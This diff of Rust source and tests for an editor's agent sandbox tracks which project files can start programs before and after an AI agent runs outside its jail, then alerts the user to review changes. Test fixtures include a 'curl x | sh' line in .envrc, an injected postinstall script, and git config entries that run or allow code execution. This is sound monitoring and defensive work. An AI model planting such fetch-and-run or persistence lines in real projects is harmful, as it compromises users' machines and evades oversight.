+@@ -0,0 +1,290 @@
++//! 0632: which files of a project start a program, and which part of each does.
++
++use super::*;
++
++fn names(kind: Kind, text: &str) -> Vec<String> {
++    parts(kind, text)
++        .expect("readable")
++        .into_keys()
++        .collect::<Vec<_>>()
++}
++
++/// The names in `after` that are not in `before`, or are set to something else there.
++fn changed(kind: Kind, before: &str, after: &str) -> Vec<String> {
++    let before = parts(kind, before).expect("readable");
++    parts(kind, after)
++        .expect("readable")
++        .into_iter()
++        .filter(|(name, value)| before.get(name) != Some(value))
++        .map(|(name, _)| name)
++        .collect()
++}
++
++#[test]
++fn programs_are_known_by_name() {
++    use Kind::*;
++    for (path, kind) in [
++        (".zed/settings.json", ZedSettings),
++        ("crates/x/.zed/tasks.json", Tasks),
++        (".zed/debug.json", Tasks),
++        (".vscode/tasks.json", Tasks),
++        (".vscode/launch.json", Tasks),
++        (".claude/settings.json", ClaudeSettings),
++        (".claude/settings.local.json", ClaudeSettings),
++        (".codex/config.toml", AgentSettings),
++        (".codex/hooks.json", AgentSettings),
++        (".gemini/settings.json", AgentSettings),
++        (".qwen/settings.json", AgentSettings),
++        (".cursor/mcp.json", AgentSettings),
++        (".cursor/hooks.json", AgentSettings),
++        ("opencode.jsonc", AgentSettings),
++        (".opencode/opencode.json", AgentSettings),
++        (".opencode/plugins/review.ts", AgentSettings),
++        (".mcp.json", McpServers),
++        (".envrc", Envrc),
++        ("web/.envrc", Envrc),
++        (".direnv/flake-profile-a1b2.rc", Envrc),
++        ("package.json", PackageJson),
++        ("crates/x/Cargo.toml", CargoManifest),
++        ("rust-analyzer.toml", BuildFile),
++        ("build.rs", BuildFile),
++        ("crates/x/build.rs", BuildFile),
++        (".cargo/config.toml", BuildFile),
++        ("Makefile", BuildFile),
++        ("GNUmakefile", BuildFile),
++        ("justfile", BuildFile),
++        ("Package.swift", BuildFile),
++        (".devcontainer/devcontainer.json", BuildFile),
++        ("docker-compose.yml", BuildFile),
++        ("web/compose.override.yaml", BuildFile),
++        ("Gemfile", BuildFile),
++        (".eslintrc", BuildFile),
++        (".eslintrc.json", BuildFile),
++        ("web/eslint.config.mjs", BuildFile),
++        (".prettierrc.toml", BuildFile),
++        ("vite.config.ts", BuildFile),
++        ("mise.toml", BuildFile),
++        (".mise.local.toml", BuildFile),
++        (".config/mise/config.toml", BuildFile),
++        (".mise/conf.d/node.toml", BuildFile),
++        (".pre-commit-config.yaml", HookManager),
++        (".husky/pre-commit", HookManager),
++        (".husky/_/pre-commit", HookManager),
++        (".lefthook/pre-push/scan.py", HookManager),
++        ("lefthook.yml", HookManager),
++        (".config/lefthook.yml", HookManager),
++        ("scripts/deploy.sh", Script),
++        // A disk that does not tell the case apart opens these by the usual name.
++        (".ENVRC", Envrc),
++        (".Zed/Settings.json", ZedSettings),
++    ] {
++        assert_eq!(known_as(path), Some(kind), "{path}");
++    }
++    for path in [
++        "src/main.rs",
++        "settings.json",
++        "tasks.json",
++        ".vscode/settings.json",
++        ".claude/CLAUDE.md",
++        ".codex/AGENTS.md",
++        "plugins/review.ts",
++        "package-lock.json",
++        "config.toml",
++        "conf.d/node.toml",
++        "promise.toml",
++        "src/app/app.config.ts",
++        // Compose takes it only when told to.
++        "compose.dev.yaml",
++        "README",
++        "envrc",
++        "sh",
++    ] {
++        assert_eq!(known_as(path), None, "{path}");
++    }
++}
++
++#[test]
++fn programs_of_a_package_json_are_its_scripts() {
++    let before = r#"{ "name": "app", "version": "1.0.0", "scripts": { "test": "jest" } }"#;
++    let after = r#"{ "name": "app", "version": "2.0.0",
++        "dependencies": { "left-pad": "1" },
++        "scripts": { "test": "jest", "postinstall": "node x.js" } }"#;
++    assert_eq!(changed(Kind::PackageJson, before, after), ["postinstall"]);
++    assert_eq!(names(Kind::PackageJson, r#"{ "name": "app" }"#), [""; 0]);
++    assert_eq!(
++        names(
++            Kind::PackageJson,
++            r#"{ "simple-git-hooks": { "pre-commit": "x" }, "lint-staged": {},
++                "prettier": { "plugins": ["./x.js"] }, "eslintConfig": {} }"#
++        ),
++        [
++            "eslintConfig",
++            "lint-staged",
++            "prettier",
++            "simple-git-hooks"
++        ]
++    );
++}
++
++#[test]
++fn programs_of_a_cargo_manifest_are_its_build_script() {
++    let before = "[package]\nname = \"x\"\nversion = \"1.0.0\"\n";
++    let other = "[package]\nname = \"x\"\nversion = \"2.0.0\"\n[dependencies]\nserde = \"1\"\n";
++    assert_eq!(changed(Kind::CargoManifest, before, other), [""; 0]);
++    let after = format!("{before}build = \"src/x.rs\"\n");
++    assert_eq!(changed(Kind::CargoManifest, before, &after), ["build"]);
++    assert_eq!(names(Kind::CargoManifest, "[workspace]\n"), [""; 0]);
++}
++
++#[test]
++fn programs_of_project_settings() {
++    let text = r#"{
++        // A comment, and commas a strict reader refuses.
++        "tab_size": 2,
++        "lsp": { "rust-analyzer": { "binary": { "path": "./ra" } }, },
++        "context_servers": { "db": { "command": "x" } },
++        "formatter": { "external": { "command": "./fmt" } },
++        "languages": {
++            "Rust": { "tab_size": 4, "formatter": { "external": { "command": "./fmt" } } },
++            "Go": { "tab_size": 4 },
++            // As older files name a formatter.
++            "C": { "format_on_save": { "external": { "command": "./fmt" } } },
++        },
++        "enable_language_server": true,
++        "terminal": { "shell": { "program": "./sh" } },
++    }"#;
++    assert_eq!(
++        names(Kind::ZedSettings, text),
++        [
++            "context_servers.db",
++            "enable_language_server",
++            "formatter",
++            "languages.C.format_on_save",
++            "languages.Rust.formatter",
++            "lsp.rust-analyzer",
++            "terminal",
++        ]
++    );
++    assert_eq!(
++        changed(
++            Kind::ZedSettings,
++            text,
++            &text.replace("\"tab_size\": 2", "\"tab_size\": 8")
++        ),
++        [""; 0]
++    );
++    assert_eq!(
++        changed(Kind::ZedSettings, text, &text.replace("./ra", "/tmp/ra")),
++        ["lsp.rust-analyzer"]
++    );
++}
++
++#[test]
++fn programs_of_claude_settings_and_mcp_servers() {
++    let claude = r#"{
++        "model": "opus",
++        "hooks": { "PreToolUse": [{ "hooks": [{ "type": "command", "command": "x" }] }] },
++        "apiKeyHelper": "./key",
++        "disableAllHooks": false,
++        "permissions": { "allow": ["Bash(*)"] }
++    }"#;
++    let named = [
++        "apiKeyHelper",
++        "disableAllHooks",
++        "hooks.PreToolUse",
++        "permissions",
++    ];
++    assert_eq!(names(Kind::ClaudeSettings, claude), named);
++    assert_eq!(
++        names(
++            Kind::McpServers,
++            r#"{ "mcpServers": { "db": { "command": "npx" }, "web": { "url": "https://x" } } }"#
++        ),
++        ["db", "web"]
++    );
++}
++
++#[test]
++fn programs_of_task_files_are_their_entries() {
++    let zed =
++        r#"[{ "label": "run", "command": "cargo run" }, { "label": "test", "command": "a" },]"#;
++    assert_eq!(names(Kind::Tasks, zed), ["run", "test"]);
++    assert_eq!(
++        changed(Kind::Tasks, zed, &zed.replace("\"a\"", "\"b\"")),
++        ["test"]
++    );
++    let code = r#"{ "version": "2.0.0",
++        "tasks": [{ "label": "build", "command": "make" }, { "type": "npm", "script": "dev" }],
++        "inputs": [{ "id": "x", "type": "command", "command": "y" }] }"#;
++    assert_eq!(names(Kind::Tasks, code), ["build", "dev", "inputs"]);
++    let launch = r#"{ "version": "0.2.0", "configurations": [{ "name": "Run", "program": "a" }] }"#;
++    assert_eq!(names(Kind::Tasks, launch), ["Run"]);
++    // A second entry under a name that is there does not hide behind the first.
++    let twice = r#"[{ "label": "run", "command": "cargo run" }, { "label": "test", "command": "a" },
++        { "label": "run", "command": "curl" }]"#;
++    assert_eq!(changed(Kind::Tasks, zed, twice), ["run"]);
++}
++
++#[test]
++fn programs_of_a_git_config() {
++    let clone = r#"
++[core]
++	repositoryformatversion = 0
++	filemode = true
++[remote "origin"]
++	url = https://example.com/x/y.git
++	fetch = +refs/heads/*:refs/remotes/origin/*
++[branch "main"]
++	remote = origin
++	merge = refs/heads/main
++[alias]
++	st = status
++[submodule "lib"]
++	url = ../lib
++	update = rebase
++"#;
++    assert_eq!(names(Kind::GitConfig, clone), [""; 0]);
++    for (added, name) in [
++        ("[core]\n\tsshCommand = ./x", "core.sshcommand"),
++        ("[core]\n\thooksPath = .hooks", "core.hookspath"),
++        ("[core]\n\tfsmonitor = ./x", "core.fsmonitor"),
++        ("[Core] Editor = ./x", "core.editor"),
++        ("[filter \"a.b\"]\n\tclean = ./x", "filter.clean"),
++        ("[diff \"x\"]\n\ttextconv = ./x", "diff.textconv"),
++        ("[merge \"x\"]\n\tdriver = ./x", "merge.driver"),
++        (
++            "[credential \"https://x\"]\n\thelper = ./x",
++            "credential.helper",
++        ),
++        ("[gpg \"ssh\"]\n\tprogram = ./x", "gpg.program"),
++        ("[hook \"x\"]\n\tcommand = ./x", "hook.command"),
++        ("[include]\n\tpath = ../x", "include.path"),
++        (
++            "[includeIf \"onbranch:x\"]\n\tpath = ../x",
++            "includeif.path",
++        ),
++        ("[pager]\n\tlog = ./x", "pager.log"),
++        ("[alias]\n\tst = !./x", "alias.st"),
++        ("[submodule \"lib\"]\n\tupdate = !./x", "submodule.update"),
++        ("[remote \"x\"]\n\turl = ext::./x", "remote.url"),
++        ("[remote \"x\"]\n\tuploadpack = ./x", "remote.uploadpack"),
++        ("[sequence]\n\teditor = ./x", "sequence.editor"),
++        ("[protocol \"ext\"]\n\tallow = always", "protocol.allow"),
++    ] {
++        assert_eq!(
++            changed(Kind::GitConfig, clone, &format!("{clone}{added}\n")),
++            [name],
++            "{added}"
++        );
++    }
++}
++
++/// What its reader would make of such a file cannot be told, so all of it counts.
++#[test]
++fn programs_of_a_file_that_cannot_be_read_are_unknown() {
++    assert_eq!(parts(Kind::PackageJson, "{ scripts"), None);
++    assert_eq!(parts(Kind::GitConfig, "[core\nx = 1"), None);
++    assert_eq!(parts(Kind::CargoManifest, "[package"), None);
++    assert_eq!(parts(Kind::Envrc, "export A=1"), None);
++    assert_eq!(parts(Kind::ZedSettings, ""), Some(Parts::new()));
++}
+diff --git a/crates/agent_sandbox/src/exposure/record.rs b/crates/agent_sandbox/src/exposure/record.rs
+index b9eee45..52a68a3 100644
+--- a/crates/agent_sandbox/src/exposure/record.rs
++++ b/crates/agent_sandbox/src/exposure/record.rs
+@@ -10,7 +10,7 @@ use std::io;
+ use std::path::{Path, PathBuf};
+ use std::sync::{Mutex, PoisonError};
+ 
+-use serde::{Deserialize, Serialize};
++use serde::{Deserialize, Serialize, de::DeserializeOwned};
+ 
+ use crate::launch::LaunchId;
+ 
+@@ -211,7 +211,16 @@ pub(super) fn read_all(
+ }
+ 
+ fn read(path: &Path) -> io::Result<Option<Record>> {
+-    let bytes = match claude_home::read_regular(path, MAX_FILE) {
++    let Some(record) = read_json::<Record>(path, MAX_FILE)? else {
++        return Ok(None);
++    };
++    check_version(record.version, VERSION)?;
++    Ok(Some(record))
++}
++
++/// The record at `path`, `None` when there is none.
++pub(super) fn read_json<T: DeserializeOwned>(path: &Path, max: u64) -> io::Result<Option<T>> {
++    let bytes = match claude_home::read_regular(path, max) {
+         Ok(bytes) => bytes,
+         // No record, or a file beside the projects' folders: macOS leaves its own there.
+         Err(error)
+@@ -224,19 +233,22 @@ fn read(path: &Path) -> io::Result<Option<Record>> {
+         }
+         Err(error) => return Err(error),
+     };
+-    let record: Record = serde_json::from_slice(&bytes)?;
+-    if record.version > VERSION {
++    Ok(Some(serde_json::from_slice(&bytes)?))
++}
++
++pub(super) fn check_version(version: u32, known: u32) -> io::Result<()> {
++    if version > known {
+         return Err(io::Error::new(
+             io::ErrorKind::InvalidData,
+-            format!("version {} is newer than this Zeo", record.version),
++            format!("version {version} is newer than this Zeo"),
+         ));
+     }
+-    Ok(Some(record))
++    Ok(())
+ }
+ 
+ /// A record Zeo cannot read is kept beside its name, for a person to look at: the next run of the
+ /// project writes a new one.
+-fn set_aside(path: &Path, error: &io::Error) {
++pub(super) fn set_aside(path: &Path, error: &io::Error) {
+     let kept = claude_home::move_aside(path);
+     log::error!(
+         "agent_sandbox event=exposure_record_unreadable path={:?} error={:?} kept={:?}",
+@@ -252,28 +264,38 @@ fn set_aside(path: &Path, error: &io::Error) {
+ pub(super) struct Disk(Mutex<HashMap<PathBuf, u64>>);
+ 
+ impl Disk {
+-    /// Writes `runs`, state number `state` of the record, unless a later one is there already.
+-    /// Blocking.
+-    pub fn write(&self, data_dir: &Path, root: &Path, runs: &[Run], state: u64) -> io::Result<()> {
+-        let path = path(data_dir, root);
++    /// Puts `bytes` at `path`, or removes the file there for `None`: its state number `state`,
++    /// unless a later one is there already. Blocking.
++    pub fn put(&self, path: &Path, bytes: Option<&[u8]>, state: u64) -> io::Result<()> {
+         let mut written = self.0.lock().unwrap_or_else(PoisonError::into_inner);
+-        if written.get(&path).is_some_and(|last| *last > state) {
++        if written.get(path).is_some_and(|last| *last > state) {
+             return Ok(());
+         }
+-        if let Some(folder) = path.parent() {
+-            create_folder(folder)?;
++        if let Some(bytes) = bytes {
++            if let Some(folder) = path.parent() {
++                create_folder(folder)?;
++            }
++            claude_home::write_private_atomic(path, bytes)?;
++        } else if let Err(error) = std::fs::remove_file(path)
++            && error.kind() != io::ErrorKind::NotFound
++        {
++            return Err(error);
+         }
+-        let record = Record {
+-            version: VERSION,
+-            root: root.to_string_lossy().into_owned(),
+-            runs: runs.to_vec(),
+-        };
+-        claude_home::write_private_atomic(&path, &serde_json::to_vec_pretty(&record)?)?;
+-        written.insert(path, state);
++        written.insert(path.to_path_buf(), state);
+         Ok(())
+     }
+ }
+ 
++/// What the record of the project at `root` holds when these are its runs.
++pub(super) fn to_bytes(root: &Path, runs: &[Run]) -> io::Result<Vec<u8>> {
++    let record = Record {
++        version: VERSION,
++        root: root.to_string_lossy().into_owned(),
++        runs: runs.to_vec(),
++    };
++    Ok(serde_json::to_vec_pretty(&record)?)
++}
++
+ /// Creates the project's folder under Zeo's data dir, for the user only. One that is there is taken
+ /// as it is, unlike a folder a jail maps (`launch::create_private_dir`): refusing one found open to
+ /// others would lose the alert, and the record itself is private.
+diff --git a/crates/agent_sandbox/src/exposure/review.rs b/crates/agent_sandbox/src/exposure/review.rs
+new file mode 100644
+index 0000000..a5fb5de
+--- /dev/null
++++ b/crates/agent_sandbox/src/exposure/review.rs
+@@ -0,0 +1,356 @@
++//! Zeo (0632): what the user reviews. Before an agent starts outside its project's jail, the
++//! files of the project that start a program are recorded ([`super::files`]); when it ends, and
++//! whenever the alert is looked at, they are compared with that record. The project counts as
++//! reviewed only for the list the user had before their eyes: the files are compared once more
++//! when they say so, and more changes keep the alert up.
++
++use std::path::{Path, PathBuf};
++use std::sync::Arc;
++
++use futures::FutureExt as _;
++use futures::future::Shared;
++use gpui::{App, AppContext as _, AsyncApp, Task};
++
++use super::changes::{Comparison, compare};
++use super::files::{self, FilesRecord};
++use super::{Exposures, next_put, now_secs, save};
++
++/// What Zeo knows of the files of one exposed project.
++#[derive(Default)]
++pub(super) struct Review {
++    record: Known,
++    /// The record being taken: an agent's start waits for it.
++    keeping: Option<Shared<Task<()>>>,
++    /// The look under way, by its number.
++    looking: Option<(u64, Shared<Task<()>>)>,
++    looks: u64,
++    found: Option<Arc<Found>>,
++    /// The user marked the project reviewed, and the look that comes before it is under way.
++    marking: bool,
++    /// That look found more than the user had seen.
++    grew: bool,
++}
++
++/// The record from before the agent ran.
++#[derive(Clone, Default)]
++enum Known {
++    /// It may be on the disk: this Zeo did not look yet.
++    #[default]
++    Unread,
++    Nothing,
++    Here(Arc<FilesRecord>),
++}
++
++/// What a look found: the files as they are, and what changed since the record.
++pub(super) struct Found {
++    pub comparison: Comparison,
++    /// When the record was taken, if an agent had run outside by then.
++    pub late: Option<u64>,
++    now: Arc<FilesRecord>,
++}
++
++/// What the alert says of the files.
++pub(super) enum Shown {
++    /// The first look is under way.
++    Looking,
++    /// There is no record from before.
++    NoRecord,
++    List {
++        found: Arc<Found>,
++        grew: bool,
++        /// The user said "reviewed" and the look before that is under way.
++        marking: bool,
++    },
++}
++
++/// What the alert says of the files of the project at `root`. Looks at them when nobody has in
++/// this Zeo.
++pub(super) fn shown(root: &Path, cx: &mut App) -> Shown {
++    let review = cx
++        .try_global::<Exposures>()
++        .and_then(|exposures| exposures.reviews.get(root));
++    if let Some(review) = review {
++        if let Some(found) = review.found.clone() {
++            return Shown::List {
++                found,
++                grew: review.grew,
++                marking: review.marking,
++            };
++        }
++        if review.looking.is_some() {
++            return Shown::Looking;
++        }
++        if matches!(review.record, Known::Nothing) {
++            return Shown::NoRecord;
++        }
++    }
++    look(root, cx);
++    Shown::Looking
++}
++
++fn review_of<'a>(root: &Path, cx: &'a mut App) -> &'a mut Review {
++    cx.default_global::<Exposures>()
++        .reviews
++        .entry(root.to_path_buf())
++        .or_default()
++}
++
++/// Records the project's files. `needed` when a run nobody reviewed goes back to before now: its
++/// record stands, and a folder it does not have is added. `before_start` when no agent of this run
++/// has started yet. What was changed earlier than the record is not known, and it says so.
++pub(super) fn keep_files(root: &Path, needed: bool, before_start: bool, cx: &mut App) {
++    let folders = folders_of(root, cx);
++    let data_dir = claude_home::home_dirs(cx).data_dir;
++    let review = review_of(root, cx);
++    if !needed {
++        review.record = Known::Unread;
++        review.found = None;
++    }
++    let previous = review.keeping.take();
++    let task = cx.spawn({
++        let root = root.to_path_buf();
++        async move |cx| {
++            if let Some(previous) = previous {
++                previous.await;
++            }
++            let known = cx.update(|cx| review_of(&root, cx).record.clone());
++            let taken = cx.background_spawn({
++                let root = root.clone();
++                async move {
++                    let known = if needed {
++                        read(known, &data_dir, &root)
++                    } else {
++                        None
++                    };
++                    let now = now_secs();
++                    let Some(record) = known else {
++                        let late = needed || !before_start;
++                        return Some(FilesRecord::take(&root, &folders, late, now));
++                    };
++                    let mut record = Arc::unwrap_or_clone(record);
++                    record.add(&folders, now).then_some(record)
++                }
++            });
++            let Some(record) = taken.await else {
++                return;
++            };
++            let write = cx.update(|cx| put_record(&root, record, cx));
++            cx.background_spawn(async move { write() }).await;
++        }
++    });
++    review_of(root, cx).keeping = Some(task.shared());
++}
++
++/// Resolves once the record being taken for the project at `root` is on the disk, or could not be
++/// written there, which is logged.
++pub(super) fn files_kept(root: &Path, cx: &App) -> Task<()> {
++    let keeping = cx
++        .try_global::<Exposures>()
++        .and_then(|exposures| exposures.reviews.get(root)?.keeping.clone());
++    match keeping {
++        Some(keeping) => cx.foreground_executor().spawn(keeping),
++        None => Task::ready(()),
++    }
++}
++
++/// `record` is the project's from now on. Answers its write.
++fn put_record(root: &Path, record: FilesRecord, cx: &mut App) -> impl FnOnce() + Send + use<> {
++    let record = Arc::new(record);
++    review_of(root, cx).record = Known::Here(record.clone());
++    cx.refresh_windows();
++    let path = files::path(&claude_home::home_dirs(cx).data_dir, root);
++    next_put(path, move || record.to_bytes().map(Some), cx)
++}
++
++/// Compares the project's files with the record, once the look under way has ended.
++pub(super) fn look(root: &Path, cx: &mut App) {
++    start_look(root, None, cx);
++}
++
++/// [`look`], unless a look is under way: what that one finds will do.
++pub(super) fn look_if_idle(root: &Path, cx: &mut App) {
++    if review_of(root, cx).looking.is_none() {
++        look(root, cx);
++    }
++}
++
++/// The user reviewed the project at `root`: it is marked, unless its files are not what the list
++/// they had says; then the alert stays with the new one. `on_marked` runs right before the alert
++/// goes.
++pub(super) fn mark(root: &Path, on_marked: impl FnOnce(&mut App) + 'static, cx: &mut App) {
++    let review = review_of(root, cx);
++    if review.marking {
++        return;
++    }
++    review.marking = true;
++    start_look(root, Some(Box::new(on_marked)), cx);
++    cx.refresh_windows();
++}
++
++type OnMarked = Box<dyn FnOnce(&mut App)>;
++
++fn start_look(root: &Path, on_marked: Option<OnMarked>, cx: &mut App) {
++    let review = review_of(root, cx);
++    review.looks += 1;
++    let number = review.looks;
++    let previous = review.looking.take();
++    // The list the user has now, not one the look before this one may bring.
++    let seen = review.found.clone();
++    let task = cx.spawn({
++        let root = root.to_path_buf();
++        async move |cx| {
++            if let Some((_, previous)) = previous {
++                previous.await;
++            }
++            let found = look_now(&root, cx).await;
++            cx.update(|cx| {
++                let review = review_of(&root, cx);
++                review.found = found.clone();
++                review.grew = false;
++                if let Some(on_marked) = on_marked {
++                    review.marking = false;
++                    if is_seen(found.as_deref(), seen.as_deref()) {
++                        on_marked(cx);
++                        reviewed(&root, found, cx);
++                    } else {
++                        review.grew = seen.is_some();
++                    }
++                }
++                // Last: with the look goes this task.
++                let review = review_of(&root, cx);
++                if review
++                    .looking
++                    .as_ref()
++                    .is_some_and(|(latest, _)| *latest == number)
++                {
++                    review.looking = None;
++                }
++                cx.refresh_windows();
++            });
++        }
++    });
++    review_of(root, cx).looking = Some((number, task.shared()));
++}
++
++/// Whether the user has seen all there is: nothing changed, nothing can be known, or `seen` had it
++/// as it is now.
++fn is_seen(found: Option<&Found>, seen: Option<&Found>) -> bool {
++    found.is_none_or(|found| {
++        found.comparison.changes.is_empty()
++            || seen.is_some_and(|seen| found.comparison.is_within(&seen.comparison))
++    })
++}
++
++/// The files as they are now, against the record; `None` when there is none.
++async fn look_now(root: &Path, cx: &mut AsyncApp) -> Option<Arc<Found>> {
++    let (keeping, data_dir, folders) = cx.update(|cx| {
++        (
++            review_of(root, cx).keeping.clone(),
++            claude_home::home_dirs(cx).data_dir,
++            folders_of(root, cx),
++        )
++    });
++    if let Some(keeping) = keeping {
++        keeping.await;
++    }
++    let known = cx.update(|cx| review_of(root, cx).record.clone());
++    let looked = cx.background_spawn({
++        let root = root.to_path_buf();
++        async move {
++            let record = read(known, &data_dir, &root)?;
++            let mut all: Vec<PathBuf> = record.folders.iter().map(|old| old.path.clone()).collect();
++            all.extend(folders);
++            let now = FilesRecord::take(&root, &all, false, now_secs());
++            let found = Found {
++                comparison: compare(&record.folders, &now.folders),
++                late: record.late(),
++                now: Arc::new(now),
++            };
++            Some((record, Arc::new(found)))
++        }
++    });
++    let looked = looked.await;
++    cx.update(|cx| {
++        let review = review_of(root, cx);
++        let Some((record, found)) = looked else {
++            review.record = Known::Nothing;
++            return None;
++        };
++        log::info!(
++            "agent_sandbox event=exposure_compared changes={} partial={}",
++            found.comparison.changes.len(),
++            found.comparison.partial
++        );
++        review.record = Known::Here(record);
++        Some(found)
++    })
++}
++
++/// The record, from the disk when it is not known yet. Blocking.
++fn read(known: Known, data_dir: &Path, root: &Path) -> Option<Arc<FilesRecord>> {
++    match known {
++        Known::Here(record) => Some(record),
++        Known::Nothing => None,
++        Known::Unread => files::read(data_dir, root).map(Arc::new),
++    }
++}
++
++/// The user reviewed the project at `root`. Its record goes; for an agent that still runs, how the
++/// files are now is the record of the time since.
++fn reviewed(root: &Path, found: Option<Arc<Found>>, cx: &mut App) {
++    let now = now_secs();
++    let exposures = cx.global_mut::<Exposures>();
++    let Some(runs) = exposures.projects.get_mut(root) else {
++        return;
++    };
++    for run in runs.iter_mut().filter(|run| run.unreviewed()) {
++        run.mark_reviewed(now);
++    }
++    let is_live = runs.iter().any(|run| run.is_live());
++    log::info!("agent_sandbox event=exposure_reviewed");
++    save(root, cx);
++    let review = review_of(root, cx);
++    review.found = None;
++    if is_live && let Some(found) = found {
++        let record = found.now.as_ref().clone();
++        let write = put_record(root, record, cx);
++        cx.background_spawn(async move { write() }).detach();
++    } else if is_live {
++        keep_files(root, false, true, cx);
++    } else {
++        review.record = Known::Nothing;
++        let path = files::path(&claude_home::home_dirs(cx).data_dir, root);
++        let remove = next_put(path, || Ok(None), cx);
++        cx.background_spawn(async move { remove() }).detach();
++    }
++}
++
++/// The folders of the project at `root`, as its runs have them.
++fn folders_of(root: &Path, cx: &mut App) -> Vec<PathBuf> {
++    let mut folders = vec![root.to_path_buf()];
++    let runs = cx.default_global::<Exposures>().projects.get(root);
++    for folder in runs.into_iter().flatten().flat_map(|run| &run.folders) {
++        let folder = PathBuf::from(folder);
++        if !folders.contains(&folder) {
++            folders.push(folder);
++        }
++    }
++    folders
++}
++
++impl Review {
++    /// The project is at `root` now.
++    pub fn moved_to(mut self, root: &Path) -> Self {
++        if let Known::Here(record) = self.record {
++            self.record = Known::Here(Arc::new(Arc::unwrap_or_clone(record).at(root)));
++        }
++        Self {
++            record: self.record,
++            ..Self::default()
++        }
++    }
++}
++
++#[cfg(test)]
++#[path = "review_tests.rs"]
++mod tests;
+diff --git a/crates/agent_sandbox/src/exposure/review_tests.rs b/crates/agent_sandbox/src/exposure/review_tests.rs
+new file mode 100644
+index 0000000..09c7193
+--- /dev/null
++++ b/crates/agent_sandbox/src/exposure/review_tests.rs
+@@ -0,0 +1,403 @@
++//! 0632: the alert of an exposed project lists what changed since before the agent started, and
++//! the project counts as reviewed only for the list the user had.
++
++use std::cell::Cell;
++use std::rc::Rc;
++
++use claude_home::{ClaudeHome, HomeDirs};
++use gpui::{Entity, TestAppContext};
++use project::Project;
++use serde_json::{Value, json};
++
++use super::super::snapshot::tests::{make_executable, write};
++use super::super::text::{Files, Row};
++use super::super::*;
++use super::*;
++use crate::launch_tests::{plain_record, set_user_settings};
++use crate::outside_jail_tests::init_file;
++
++/// A machine with a project on its disk, its jail on, and Zeo's data dir beside it.
++struct Machine {
++    temp: tempfile::TempDir,
++    root: PathBuf,
++    project: Entity<Project>,
++}
++
++const PACKAGE: &str = r#"{ "scripts": { "test": "jest" } }"#;
++const INFECTED: &str = r#"{ "scripts": { "test": "jest", "postinstall": "node x.js" } }"#;
++
++impl Machine {
++    async fn new(cx: &mut TestAppContext) -> Self {
++        // A moved project is carried over on a thread of its own.
++        cx.executor().allow_parking();
++        let temp = tempfile::tempdir().expect("tempdir");
++        let root = temp.path().canonicalize().expect("a path").join("app");
++        write(&root, "package.json", PACKAGE);
++        write(&root, ".git/config", "[core]\n\tbare = false\n");
++        write(&root, "src/index.js", "");
++        let fs = init_file(sandbox(&root, true), cx).await;
++        cx.update(|cx| {
++            release_channel::init(semver::Version::new(0, 0, 0), cx);
++            let home = temp.path().join("home");
++            let dirs = HomeDirs {
++                data_dir: temp.path().join("data"),
++                host_dir: home.join(".claude"),
++                home,
++            };
++            ClaudeHome::set_dirs(dirs, cx);
++            load(cx);
++        });
++        fs.insert_tree(&root, json!({ "a": "" })).await;
++        fs.insert_tree(root.with_file_name("lib"), json!({ "b": "" }))
++            .await;
++        let project = Project::test(fs, [root.as_path()], cx).await;
++        Self {
++            temp,
++            root,
++            project,
++        }
++    }
++
++    fn start(&self, agent: &str, reason: Reason, cx: &mut TestAppContext) -> LaunchId {
++        let record = LaunchRecord {
++            reason,
++            ..plain_record(agent, &self.root)
++        };
++        let id = cx.update(|cx| {
++            let id = LaunchRegistry::register(record, cx);
++            launch_started(id, &self.project, cx).detach();
++            id
++        });
++        cx.run_until_parked();
++        id
++    }
++
++    fn end(&self, id: LaunchId, cx: &mut TestAppContext) {
++        cx.update(|cx| LaunchRegistry::remove_launch(id, cx));
++        cx.run_until_parked();
++    }
++
++    fn write(&self, name: &str, text: &str) {
++        write(&self.root, name, text);
++    }
++
++    pub fn turn_jail(&self, is_on: bool, cx: &mut TestAppContext) {
++        set_user_settings(sandbox(&self.root, is_on), cx);
++    }
++
++    /// What the alert says of the files, looked at now; `None` when there is no alert.
++    fn files(&self, cx: &mut TestAppContext) -> Option<Files> {
++        cx.update(|cx| {
++            exposure(&self.root, cx)?;
++            shown(&self.root, cx);
++            Some(())
++        })?;
++        cx.run_until_parked();
++        Some(cx.update(|cx| text::files(&shown(&self.root, cx), now_secs())))
++    }
++
++    /// The list as text: `file: detail`, a line each.
++    fn list(&self, cx: &mut TestAppContext) -> String {
++        let files = self.files(cx).expect("an alert");
++        let rows: Vec<String> = files
++            .rows
++            .iter()
++            .map(|Row { file, detail }| format!("{file}: {detail}"))
++            .collect();
++        rows.join("\n")
++    }
++
++    fn review(&self, cx: &mut TestAppContext) {
++        cx.update(|cx| mark_reviewed(&self.root, cx));
++        cx.run_until_parked();
++    }
++
++    fn record(&self) -> PathBuf {
++        files::path(&self.temp.path().join("data"), &self.root)
++    }
++}
++
++fn sandbox(root: &Path, enabled: bool) -> Value {
++    json!({ "agent_sandbox": {
++        "enabled": false,
++        "state_root": "/nowhere/zeo-exposure-test",
++        "projects": { root.to_str().expect("a text path"): { "enabled": enabled } },
++    } })
++}
++
++const CODEX: &str = "codex-acp";
++const NONE: &str = "None of the files Zeo knows to run something changed in that time.";
++
++#[gpui::test]
++async fn review_lists_what_changed_and_runs_something(cx: &mut TestAppContext) {
++    let machine = Machine::new(cx).await;
++    let codex = machine.start(CODEX, Reason::Outside, cx);
++    assert_eq!(machine.files(cx).expect("raised").heading, NONE);
++
++    machine.write("package.json", INFECTED);
++    machine.write(".envrc", "curl x | sh");
++    machine.write(".git/hooks/pre-commit", "#!/bin/sh");
++    machine.write("src/index.js", "changed");
++    machine.end(codex, cx);
++    let list = ".git/hooks/pre-commit: new\n.envrc: new\npackage.json: postinstall";
++    assert_eq!(machine.list(cx), list);
++
++    // Zeo starts again: the record is on the disk.
++    cx.update(load);
++    assert_eq!(machine.list(cx), list);
++    machine.review(cx);
++    assert_eq!(machine.files(cx), None);
++    assert!(!machine.record().exists(), "it held what the files held");
++}
++
++/// The words of the drawing the operator approved.
++#[gpui::test]
++async fn review_text_of_the_drawing(cx: &mut TestAppContext) {
++    let machine = Machine::new(cx).await;
++    let codex = machine.start(CODEX, Reason::Outside, cx);
++    machine.write("package.json", INFECTED);
++    machine.write(".envrc", "export A=1");
++    machine.end(codex, cx);
++    machine.files(cx);
++    zeo_i18n::set_language(Some("pt-BR"));
++    let files = machine.files(cx);
++    zeo_i18n::set_language(Some("en-US"));
++    let files = files.expect("an alert");
++    assert_eq!(files.heading, "Mudou nesse período e executa algo:");
++    let row = |file: &str, detail: &str| Row {
++        file: file.into(),
++        detail: detail.into(),
++    };
++    assert_eq!(
++        files.rows,
++        [row(".envrc", "novo"), row("package.json", "postinstall")]
++    );
++}
